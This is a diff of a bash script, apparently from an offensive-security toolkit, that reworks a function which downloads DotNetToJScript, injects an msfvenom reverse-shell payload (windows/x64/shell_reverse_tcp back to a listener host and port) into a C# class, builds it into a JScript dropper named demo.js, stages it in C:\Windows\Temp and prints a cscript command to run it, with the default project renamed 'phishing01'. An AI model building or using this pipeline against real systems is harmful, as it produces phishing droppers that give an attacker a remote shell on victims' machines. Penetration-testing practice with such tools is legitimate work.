@@ -141,26 +141,27 @@ create_injection_payload_dll_custom() {
 create_DotNetToJScript() {
     local url="https://github.com/nicholas-yjtang/DotNetToJScript/archive/refs/heads/master.zip"
     if [[ -z $dotnet_project_name ]]; then
-        dotnet_project_name="DotNetToJScript"
+        dotnet_project_name="phishing01"
     fi
+    local dotnet_to_jscript_dir="DotNetToJScript"
     echo "Creating DotNetToJScript project $dotnet_project_name"
-    if [[ ! -d $dotnet_project_name ]]; then
+    if [[ ! -d $dotnet_to_jscript_dir ]]; then
         echo "Downloading DotNetToJScript project"
         wget -q $url -O master.zip
         unzip -q master.zip
         rm master.zip
-        mv DotNetToJScript-master $dotnet_project_name
+        mv DotNetToJScript-master $dotnet_to_jscript_dir
     fi    
-    if [[ -z $payload_type ]]; then
-        payload_type="windows/x64/shell_reverse_tcp"
+    if [[ -d $dotnet_project_name ]]; then
+        rm -rf $dotnet_project_name
     fi
-    local payload_type_local=$payload_type    
-    if [[ -z $payload_output ]]; then
-        payload_output="payload.cs"
+    cp -rf $dotnet_to_jscript_dir $dotnet_project_name
+    if [[ ! -f $dotnet_project_name/$dotnet_project_name.sln ]]; then
+        mv $dotnet_project_name/$dotnet_to_jscript_dir.sln $dotnet_project_name/$dotnet_project_name.sln
     fi
-    local payload_output_local="$payload_output"
-    msfvenom -p $payload_type_local LHOST=$host_ip LPORT=$host_port -f csharp -o $payload_output_local >> $trail_log
-    payload=$(cat $payload_output_local)
+    local payload_format="csharp"
+    generate_msfvenom_payload
+    payload=$(cat $payload_output)
     payload=$(escape_sed "$payload")
     sed -i -E 's/\{payload\}/'"$payload"'/g' $dotnet_project_name/ExampleAssembly/ShellClass.cs
     sed -i -E "s/TestClass\.cs/ShellClass.cs/g" $dotnet_project_name/ExampleAssembly/ExampleAssembly.csproj
@@ -169,6 +170,7 @@ create_DotNetToJScript() {
     build_dotnet "$dotnet_project_name"
     local target_command="DotNetToJScript.exe ExampleAssembly.dll --lang=Jscript --ver=v4  -c ShellClass -o demo.js"
     run_dotnet "$dotnet_project_name"
+    unzip -o $target_build_dir.zip
     generate_windows_download "$target_build_dir/demo.js" "C:\\Windows\\Temp\\demo.js"
     echo "cmd /c \"cscript.exe c:\\Windows\\Temp\\demo.js\""
 }
